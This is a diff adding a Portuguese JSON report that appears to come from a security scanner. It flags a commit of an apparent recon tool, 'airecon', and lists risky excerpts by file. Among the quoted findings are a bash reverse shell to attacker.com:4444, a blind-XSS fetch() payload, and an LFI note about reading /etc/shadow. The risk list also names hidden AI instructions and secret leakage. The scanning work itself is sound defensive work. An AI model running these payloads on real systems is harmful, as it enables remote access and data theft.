@@ -1,0 +1,182 @@
+[
+ {
+  "commit": "e5bb22b5089f21c73472461795abfe6b1f3f9b8f",
+  "data": "2026-12-26",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "airecon/proxy/agent/models.py",
+    84,
+    "raw = str(os.environ.get(\"AIRECON_EVIDENCE_DEDUP_SCAN\", \"\")).strip()"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "airecon/proxy/data/ab_signals.json",
+    181,
+    "{\"label\": \"Reverse shell\",      \"payload\": \"bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'\"}"
+   ],
+   [
+    "Envio de dado para fora",
+    "airecon/proxy/data/tools_meta.json",
+    619,
+    "\"dalfox\": \"[BLIND XSS] Dalfox failed. SUGGESTION: Use <U+0060>interactsh-client<U+0060> and manually inject payload <U+0060><script>fetch('http://[id].interact."
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "airecon/proxy/fuzzer.py",
+    3050,
+    "(\"path_traversal\", \"lfi\"): \"Read arbitrary local files including /etc/shadow\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "airecon/proxy/data/ab_signals.json"
+   ],
+   [
+    "alto",
+    "Copia todas as variáveis de ambiente (leva todas as chaves)",
+    "airecon/proxy/agent/models.py"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "airecon/proxy/data/tools_meta.json"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "airecon/proxy/data/attack_chains.json"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "airecon/proxy/fuzzer.py"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "airecon/proxy/data/ab_signals.json"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "airecon/proxy/data/ab_signals.json"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "airecon/__main__.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "airecon/proxy/agent/validators.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: padrão de busca)",
+    "airecon/proxy/agent/validators.py"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "tests/proxy/test_validation.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "CHANGELOG.txt"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "airecon/containers/Dockerfile"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: frase de proibição ou bloqueio)",
+    "scripts/install.sh"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "airecon/proxy/agent/loop_objectives.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "airecon/containers/caido-setup"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: repassa o ambiente a um processo local)",
+    "airecon/proxy/context_budget.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "tests/proxy/agent/test_python_session_isolation.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "airecon/proxy/data/fuzzer_data.json"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "airecon/proxy/agent/auth_manager.py"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "airecon/__main__.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "airecon/proxy/agent/adaptive_learning.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "airecon/containers/Dockerfile"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "tests/proxy/test_validation.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "airecon/proxy/data/attack_chains.json"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "airecon/proxy/skills/frameworks/flask.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "airecon/containers/Dockerfile"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "airecon/proxy/mcp.py"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "airecon/proxy/agent/target_profiler.py"
+   ]
+  ]
+ }
+]
